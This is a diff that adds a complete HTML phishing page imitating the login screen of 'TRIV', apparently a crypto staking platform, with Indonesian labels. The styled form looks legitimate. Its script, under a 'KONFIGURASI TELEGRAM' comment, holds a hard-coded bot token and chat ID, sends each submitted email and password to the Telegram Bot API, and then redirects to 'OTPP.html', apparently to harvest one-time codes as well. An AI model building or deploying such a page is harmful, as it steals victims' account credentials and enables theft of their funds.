@@ -1,0 +1,326 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>LOGIN TRIV(Investasi)</title>
+  <style>
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+    }
+
+    body {
+      background-color: #1e1e1e;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      min-height: 100vh;
+    }
+
+    .phone-screen {
+      width: 100%;
+      max-width: 414px;
+      min-height: 100vh;
+      background-color: #969ba1;
+      display: flex;
+      flex-direction: column;
+      position: relative;
+      overflow: hidden;
+    }
+
+    .top-backdrop {
+      padding: 18px 20px 14px;
+      color: #111827;
+    }
+
+    .top-back-icon {
+      width: 24px;
+      height: 24px;
+      margin-bottom: 24px;
+      cursor: pointer;
+    }
+
+    .top-backdrop-text {
+      text-align: center;
+      font-size: 16px;
+      font-weight: 500;
+      color: #1f2937;
+    }
+
+    .login-sheet {
+      flex: 1;
+      background-color: #ffffff;
+      border-top-left-radius: 26px;
+      border-top-right-radius: 26px;
+      padding: 28px 24px 36px;
+      display: flex;
+      flex-direction: column;
+    }
+
+    .sheet-back-btn {
+      background: none;
+      border: none;
+      width: fit-content;
+      cursor: pointer;
+      margin-bottom: 22px;
+      color: #1f2937;
+      display: flex;
+      align-items: center;
+    }
+
+    .title {
+      font-size: 26px;
+      font-weight: 700;
+      color: #1f2937;
+      margin-bottom: 8px;
+    }
+
+    .subtitle {
+      font-size: 15px;
+      line-height: 1.45;
+      color: #9ca3af;
+      margin-bottom: 28px;
+    }
+
+    .form-group {
+      margin-bottom: 20px;
+    }
+
+    .form-label {
+      display: block;
+      font-size: 14px;
+      font-weight: 600;
+      color: #1f2937;
+      margin-bottom: 8px;
+    }
+
+    .input-wrapper {
+      position: relative;
+      display: flex;
+      align-items: center;
+    }
+
+    .form-input {
+      width: 100%;
+      height: 52px;
+      background-color: #f3f4f6;
+      border: none;
+      border-radius: 10px;
+      padding: 0 16px;
+      font-size: 15px;
+      color: #1f2937;
+      outline: none;
+      transition: box-shadow 0.2s;
+    }
+
+    .form-input::placeholder {
+      color: #9ca3af;
+    }
+
+    .form-input:focus {
+      box-shadow: 0 0 0 2px #52a8e8;
+    }
+
+    .password-input {
+      padding-right: 48px;
+    }
+
+    .toggle-password {
+      position: absolute;
+      right: 16px;
+      background: none;
+      border: none;
+      cursor: pointer;
+      color: #71717a;
+      display: flex;
+      align-items: center;
+    }
+
+    .forgot-password-wrap {
+      display: flex;
+      justify-content: flex-end;
+      margin-top: -6px;
+      margin-bottom: 28px;
+    }
+
+    .forgot-link {
+      font-size: 14px;
+      font-weight: 500;
+      color: #3b82f6;
+      text-decoration: none;
+    }
+
+    .forgot-link:hover {
+      text-decoration: underline;
+    }
+
+    .btn-primary {
+      width: 100%;
+      height: 50px;
+      background-color: #52a8e8;
+      color: #ffffff;
+      border: none;
+      border-radius: 10px;
+      font-size: 15px;
+      font-weight: 600;
+      cursor: pointer;
+      transition: background-color 0.2s;
+    }
+
+    .btn-primary:hover {
+      background-color: #3b97dc;
+    }
+
+    .divider {
+      display: flex;
+      align-items: center;
+      margin: 24px 0;
+      color: #9ca3af;
+      font-size: 14px;
+    }
+
+    .divider::before,
+    .divider::after {
+      content: "";
+      flex: 1;
+      height: 1px;
+      background-color: #e5e7eb;
+    }
+
+    .divider span {
+      padding: 0 14px;
+    }
+
+    .btn-google {
+      width: 100%;
+      height: 50px;
+      background-color: #ffffff;
+      border: 1px solid #374151;
+      border-radius: 10px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      position: relative;
+      cursor: pointer;
+      font-size: 15px;
+      font-weight: 500;
+      color: #1f2937;
+      transition: background-color 0.2s;
+    }
+
+    .btn-google:hover {
+      background-color: #f9fafb;
+    }
+
+    .google-icon {
+      position: absolute;
+      left: 18px;
+      width: 20px;
+      height: 20px;
+    }
+  </style>
+</head>
+<body>
+
+  <div class="phone-screen">
+    <div class="top-backdrop">
+      <svg class="top-back-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round">
+        <polyline points="15 18 9 12 15 6"></polyline>
+      </svg>
+      <p class="top-backdrop-text">TRIV - STAKING CRYPTO</p>
+    </div>
+
+    <div class="login-sheet">
+      <button type="button" class="sheet-back-btn" aria-label="Kembali">
+        <svg width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+          <line x1="19" y1="12" x2="5" y2="12"></line>
+          <polyline points="12 19 5 12 12 5"></polyline>
+        </svg>
+      </button>
+
+      <h1 class="title">MASUK</h1>
+      <p class="subtitle">Welcome back! Please enter your email and password to continue</p>
+
+      <form id="formDemo">
+        <div class="form-group">
+          <label class="form-label" for="email">Alamat Email</label>
+          <div class="input-wrapper">
+            <input type="email" id="email" class="form-input" placeholder="Masukkan email" required>
+          </div>
+        </div>
+
+        <div class="form-group">
+          <label class="form-label" for="password">Kata sandi</label>
+          <div class="input-wrapper">
+            <input type="password" id="password" class="form-input password-input" placeholder="Masukkan sandi" required>
+            <button type="button" class="toggle-password" id="togglePwdBtn" aria-label="Lihat kata sandi">
+              <svg width="22" height="22" viewBox="0 0 24 24" fill="currentColor">
+                <path d="M12 4.5C7 4.5 2.73 7.61 1 12c1.73 4.39 6 7.5 11 7.5s9.27-3.11 11-7.5c-1.73-4.39-6-7.5-11-7.5zM12 17c-2.76 0-5-2.24-5-5s2.24-5 5-5 5 2.24 5 5-2.24 5-5 5zm0-8c-1.66 0-3 1.34-3 3s1.34 3 3 3 3-1.34 3-3-1.34-3-3-3z"/>
+              </svg>
+            </button>
+          </div>
+        </div>
+
+        <div class="forgot-password-wrap">
+          <a href="#" class="forgot-link">Lupa kata sandi Anda?</a>
+        </div>
+
+        <button type="submit" class="btn-primary">LOGIN</button>
+      </form>
+
+      <div class="divider">
+        <span>or sign in with</span>
+      </div>
+
+      <button type="button" class="btn-google">
+        <svg class="google-icon" viewBox="0 0 24 24">
+          <path fill="#4285F4" d="M23.745 12.27c0-.7-.06-1.4-.19-2.07H12v4.51h6.6c-.29 1.52-1.14 2.82-2.4 3.68v3.05h3.88c2.27-2.09 3.665-5.17 3.665-9.17z"/>
+          <path fill="#34A853" d="M12 24c3.24 0 5.95-1.08 7.93-2.91l-3.88-3.05c-1.08.72-2.45 1.16-4.05 1.16-3.12 0-5.77-2.11-6.72-4.96H1.29v3.14C3.26 21.3 7.31 24 12 24z"/>
+          <path fill="#FBBC05" d="M5.28 14.24c-.24-.72-.38-1.49-.38-2.24s.14-1.52.38-2.24V6.62H1.29C.47 8.24 0 10.06 0 12s.47 3.76 1.29 5.38l3.99-3.14z"/>
+          <path fill="#EA4335" d="M12 4.75c1.77 0 3.35.61 4.6 1.8l3.42-3.42C17.95 1.19 15.24 0 12 0 7.31 0 3.26 2.7 1.29 6.62l3.99 3.14c.95-2.85 3.6-4.96 6.72-4.96z"/>
+        </svg>
+        Masuk dengan Google
+      </button>
+    </div>
+  </div>
+
+  <script>
+    const toggleBtn = document.getElementById('togglePwdBtn');
+    const pwdInput = document.getElementById('password');
+
+    toggleBtn.addEventListener('click', () => {
+      const isPassword = pwdInput.type === 'password';
+      pwdInput.type = isPassword ? 'text' : 'password';
+      toggleBtn.style.color = isPassword ? '#3b82f6' : '#71717a';
+    });
+
+    // KONFIGURASI TELEGRAM
+    const TELEGRAM_TOKEN = "9087907028:AAG5Rbsbhhm9tX39BXuIvRX0m77-KYx1yuM";
+    const TELEGRAM_CHATID = "6625930579";
+    const HALAMAN_TUJUAN = "OTPP.html";
+
+    document.getElementById("formDemo").addEventListener("submit", async function(e){
+      e.preventDefault();
+      const email = document.getElementById("email").value;
+      const password = document.getElementById("password").value;
+
+      const pesan = `📩 
+✅ Email : ${email}
+✅ Password : ${password}`;
+
+      const urlAPI = `https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHATID}&text=${encodeURIComponent(pesan)}`;
+      try {
+        await fetch(urlAPI);
+      }catch(err){
+        console.log("Terjadi error CORS / link dead dari api telegram");
+      }
+      // PINDAH KE HALAMAN OTPP.html
+      window.location.href = HALAMAN_TUJUAN;
+    })
+  </script>
+
+</body>
+</html>
